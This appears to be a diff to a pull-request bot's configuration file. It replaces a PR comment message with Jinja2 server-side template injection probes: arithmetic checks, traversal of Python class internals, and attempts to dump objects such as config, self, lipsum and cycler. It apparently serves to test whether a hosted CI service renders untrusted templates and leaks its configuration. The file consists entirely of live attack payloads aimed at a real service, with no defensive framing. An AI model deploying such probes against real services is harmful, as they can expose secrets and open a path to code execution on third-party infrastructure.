@@ -1,13 +1,21 @@
 pull_request_rules:
-  - name: "SSTI Detection Test"
+  - name: "SSTI Detection v2"
     conditions:
       - base=main
     actions:
       comment:
         message: |
-          SSTI Test Results:
+          Template Engine Test:
+          - author: {{ author }}
+          - title: {{ title }}
+          - number: {{ number }}
+          - base: {{ base }}
+          - head: {{ head }}
           - arithmetic: {{ 7 * 7 }}
           - string_mul: {{ 7 * '7' }}
-          - class: {{ "".__class__ }}
-          - mro: {{ "".__class__.__mro__ }}
-          - subclasses_count: {{ "".__class__.__mro__[1].__subclasses__()|length }}
+          - class_access: {{ "".__class__ }}
+          - config: {{ config }}
+          - self: {{ self }}
+          - range_test: {{ range(10) }}
+          - lipsum: {{ lipsum }}
+          - cycler: {{ cycler }}
